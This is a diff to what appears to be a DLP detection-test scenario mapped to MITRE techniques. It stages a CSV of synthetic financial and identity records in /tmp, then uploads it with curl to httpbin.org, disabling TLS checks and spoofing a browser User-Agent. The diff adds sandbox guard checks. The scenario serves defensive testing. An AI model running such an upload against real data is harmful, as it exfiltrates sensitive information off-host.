@@ -33,7 +33,7 @@ an external unmanaged web service triggers Enterprise DLP inspection and policy 
 `id: step-01` · identity `svc-backup` · [`T1074.001`](https://attack.mitre.org/techniques/T1074/001/)
 
 ```bash
-mkdir -p /tmp/cortex_dlp_saas
+rm -rf /tmp/cortex_dlp_saas && mkdir -m 700 /tmp/cortex_dlp_saas || { echo "sandbox /tmp/cortex_dlp_saas could not be created fresh: something else is at that path" >&2; exit 1; }
 cat << 'EOF' > /tmp/cortex_dlp_saas/q4_unreleased_financials.csv
 Account_ID,Client_Name,Q4_Revenue,SSN,Tax_ID,Wire_Routing
 CORP-901,MegaCorp Inc,$14,500,000,987-65-4320,12-3456789,021000021
@@ -51,6 +51,7 @@ EOF
 `id: step-02` · identity `svc-backup` · [`T1567.002`](https://attack.mitre.org/techniques/T1567/002/) · descends from `step-01` via `network_session`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortex_dlp_saas 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortex_dlp_saas is missing or not ours: step-01 did not complete" >&2; exit 1; }
 curl -sk -X POST -F "file=@/tmp/cortex_dlp_saas/q4_unreleased_financials.csv" \
   -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" \
   https://httpbin.org/post || true
